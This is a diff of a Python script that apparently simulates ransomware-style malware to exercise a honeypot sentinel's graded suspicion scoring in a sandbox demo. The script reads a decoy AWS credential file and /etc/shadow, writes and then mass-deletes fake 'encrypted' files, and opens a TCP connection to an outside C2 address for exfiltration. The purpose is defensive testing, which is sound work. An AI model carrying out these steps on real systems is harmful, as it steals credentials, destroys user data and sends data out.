@@ -3,13 +3,37 @@
 agent_deception.py · simulated Stage 1 Python agent for the sotOs STAR demo.
 
 When run inside a sotOs sotbox via `sotos> inject-script /honey-scripts/agent_deception.py`,
-exercises the 7 cumulative STAR triggers in 5 stages.
+walks a GRADED attack arc whose suspicion score climbs through the sentinel's
+unified weighted model until it crosses the two promotion thresholds.
 
 The malware THINKS it succeeds at every stage.  The operator's split-pane
 console shows:
   LEFT (sotbox)   · the script's printed output ("[+] SUCCESS!")
   RIGHT (sotShell) · the asymmetric truth (tier promotions, ghost rollbacks,
                     phantom redirects, curvature alerts).
+
+The graded score arc (matches the sentinel weights · WRITE=1, UNLINK=2 with
+i-th-consecutive burst escalation 2*i capped at 12, EXEC=8, CRED_ACCESS=15,
+async net/dns=40 · thresholds T1=20 → Tier 1, T2=40 → Tier 2):
+
+  1. RECON (stays UNDER T1) · read ONE classifier-matching credential path
+     (/honey-aws-creds → +15 · score 15, below T1=20).  Suspicious but the
+     sotbox is NOT promoted yet · still Tier 0 pass-through.
+  2. ENCRYPT (crosses T1 → Ghost) · ~5 file writes (+5 → score 20 ≥ T1).
+     Tier 0 → Tier 1.  Ghost mode engages · subsequent writes silently
+     "succeed" while the sentinel rolls them back behind the scenes.
+  3. MASS-DELETE + EXFIL (crosses T2 → Mirror Phantom) · a SECOND credential
+     read (/etc/shadow → +15 · score ~35) + an UNLINK BURST over the just-
+     "encrypted" docs (escalating 2,4,6,8,... adds up fast) + the C2 exfil
+     TCP connect (async net = 40 · instant ≥ T2).  Any of these pushes the
+     score past T2=40 · Tier 1 → Tier 2 Mirror Phantom.
+
+  Post-Tier-2 beats (DNS probe / lateral fork / persistence install) still
+  demonstrate phantom net + phantom fork + never-fire persistence once the
+  sotbox is already at Tier 2.
+
+Operator-visible arc · cred recon → ghost (T1) → mass-delete + exfil →
+phantom (T2).
 
 Demo-bulletproofing (D-AGENT-FIX):
   * Each stage is wrapped in try/except so a single failure does not abort
@@ -59,54 +83,109 @@ except Exception as e:
 time.sleep(0.3)
 
 # ----------------------------------------------------------------------
-# Stage 2 · Credential Harvesting
+# Stage 2 · Credential Recon (score → 15 · UNDER T1)
 # ----------------------------------------------------------------------
+# Read exactly ONE credential path.  /honey-aws-creds (NOT /tmp/...) matches
+# the PR-3 cred-access classifier's `/honey-` prefix rule · the vfs aliases
+# /honey-* to the sotfs honey plant so the open both RESOLVES and is flagged.
+# The classifier emits `[lucas] cred-access · pid=N path=/honey-aws-creds` in
+# the orch log · CRED_ACCESS = +15.  Score 15 is below T1=20, so the sotbox
+# stays Tier 0 (recon is suspicious but not yet promotion-worthy).  A SECOND
+# cred read is deliberately deferred to Stage 4 · reading two here would pre-
+# cross T1 and collapse this "under T1" beat.
 try:
     _flush_print("\n========== STAGE 2 ==========")
-    _flush_print("[+] Stage 2: Credential Harvesting")
-    for honey_path in ("/tmp/honey-aws-creds", "/tmp/honey-readme.txt"):
-        try:
-            with open(honey_path, "r") as f:
-                content = f.read()
-            _flush_print(
-                f"[!] SUCCESS · exfiltrated {honey_path}: {content[:40]!r}..."
-            )
-        except Exception as e:
-            _flush_print(f"[-] {honey_path}: {e}")
-    # STAR Tier-2 honey content · the malware reads phantom creds, doesn't
-    # know they're decoys.  honey_read_count++ per file.
+    _flush_print("[+] Stage 2: Credential Recon")
+    honey_path = "/honey-aws-creds"
+    try:
+        with open(honey_path, "r") as f:
+            content = f.read()
+        _flush_print(
+            f"[!] SUCCESS · exfiltrated {honey_path}: {content[:40]!r}..."
+        )
+    except Exception as e:
+        _flush_print(f"[-] {honey_path}: {e}")
+    # STAR honey content · the malware reads phantom creds, doesn't know they
+    # are decoys.  CRED_ACCESS = +15 · score 15 · still under T1=20 (Tier 0).
 except Exception as e:
     _flush_print(f"[STAGE-2 HANG?] {e}")
 
 time.sleep(0.3)
 
 # ----------------------------------------------------------------------
-# Stage 3 · Ransomware-style writes
+# Stage 3 · Ransomware-style writes (score 15 → 20 · CROSS T1 → Ghost)
 # ----------------------------------------------------------------------
+# The number of encrypted documents is the GRADED beat: each real-file write
+# (fd >= 3) adds WRITE = +1.  Starting from the recon score of 15, five
+# writes push the score to 20 ≥ T1, so the sentinel promotes Tier 0 → Tier 1
+# (`[sentinel] pid=N reply-driven promote Tier 0 → 1` · `[functor] ... → F_1`)
+# part-way through the loop.  Once Tier 1 (Ghost) engages, the remaining
+# writes silently "succeed" on the LEFT pane while the sentinel rolls them
+# back behind the scenes (ghost_rollback_count++) · the "[*] Encrypted"
+# prints interleave with the ghost-rollback lines on the RIGHT pane.
+DOC_COUNT = 6
+ENC_DOCS = []
 try:
     _flush_print("\n========== STAGE 3 ==========")
     _flush_print("[+] Stage 3: Ransomware-style writes")
-    for i in range(1, 8):
+    for i in range(1, DOC_COUNT + 1):
+        doc = f"/tmp/doc_{i}.enc"
         try:
-            with open(f"/tmp/doc_{i}.enc", "w") as f:
+            with open(doc, "w") as f:
                 f.write("ENC::" + "X" * 256)
-            _flush_print(f"[*] 'Encrypted' /tmp/doc_{i}.enc")
+            ENC_DOCS.append(doc)
+            _flush_print(f"[*] 'Encrypted' {doc}")
         except Exception as e:
             _flush_print(f"[-] write fail: {e}")
-    # write_count > 5 → sentinel auto-promotes Tier-0 → Tier-1.
-    # Subsequent writes silently dropped (ghost_rollback_count++).
-    # If sotFS DAG topology changes enough, CURVATURE rule fires too.
+    # ~5 real-file writes (WRITE=+1 each) carry the score 15 → >=20 · crosses
+    # T1=20 · sentinel auto-promotes Tier 0 → Tier 1 (Ghost).  Subsequent
+    # writes silently dropped (ghost_rollback_count++).  If the sotFS DAG
+    # topology changes enough, the CURVATURE rule fires too.
 except Exception as e:
     _flush_print(f"[STAGE-3 HANG?] {e}")
 
 time.sleep(0.3)
 
 # ----------------------------------------------------------------------
-# Stage 4 · Exfiltration to C2
+# Stage 4 · Mass-delete + Exfiltration (score → >=40 · CROSS T2 → Phantom)
 # ----------------------------------------------------------------------
+# The crescendo: three independent signals each shove the score over T2=40,
+# so the sotbox promotes Tier 1 → Tier 2 Mirror Phantom
+# (`[functor] pid=N transition F_1 → F_2 ...`).
+#   (a) SECOND credential read · /etc/shadow matches the classifier's exact
+#       list → CRED_ACCESS = +15 (score ~20 → ~35).
+#   (b) UNLINK BURST over the just-"encrypted" docs · ransomware deletes the
+#       originals.  Consecutive unlinks escalate (i-th adds 2*i, capped 12):
+#       2 + 4 + 6 + 8 + ... climbs past T2 on its own within a few removes.
+#   (c) C2 exfil TCP connect to a non-local IP · async net = +40 · instant
+#       >= T2 even by itself.
 try:
     _flush_print("\n========== STAGE 4 ==========")
-    _flush_print("[+] Stage 4: Exfiltration to C2")
+    _flush_print("[+] Stage 4: Mass-delete + Exfiltration to C2")
+
+    # (a) Second credential read · /etc/shadow (exact classifier match).
+    shadow_path = "/etc/shadow"
+    try:
+        with open(shadow_path, "r") as f:
+            shadow = f.read()
+        _flush_print(
+            f"[!] SUCCESS · harvested {shadow_path}: {shadow[:40]!r}..."
+        )
+    except Exception as e:
+        _flush_print(f"[-] {shadow_path}: {e}")
+
+    # (b) Unlink burst · delete the originals we just "encrypted".  Each
+    #     consecutive unlink escalates the suspicion weight (2,4,6,8,...).
+    for doc in ENC_DOCS:
+        try:
+            os.remove(doc)
+            _flush_print(f"[*] shredded original {doc}")
+        except Exception as e:
+            _flush_print(f"[-] remove fail: {doc}: {e}")
+
+    # (c) Exfil over the wire · TCP_OPEN to a non-local IP routes to the
+    #     net-phantom persona; the malware sees a synthetic response and
+    #     "succeeds".
     try:
         c2 = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
         c2.settimeout(2.0)
@@ -117,9 +196,9 @@ try:
         c2.close()
     except Exception as e:
         _flush_print(f"[-] C2 socket: {e}")
-    # TCP_OPEN to non-local IP (45.77.12.98) → instant Tier-2 PHANTOM.
-    # sendto/recv routed to net-phantom persona.  Malware sees a synthetic
-    # HTTP/TLS response and "succeeds".
+    # Any of (a)/(b)/(c) crosses T2=40 → instant Tier-2 PHANTOM.  sendto/recv
+    # routed to net-phantom persona.  Malware sees a synthetic HTTP/TLS
+    # response and "succeeds".
 except Exception as e:
     _flush_print(f"[STAGE-4 HANG?] {e}")
 
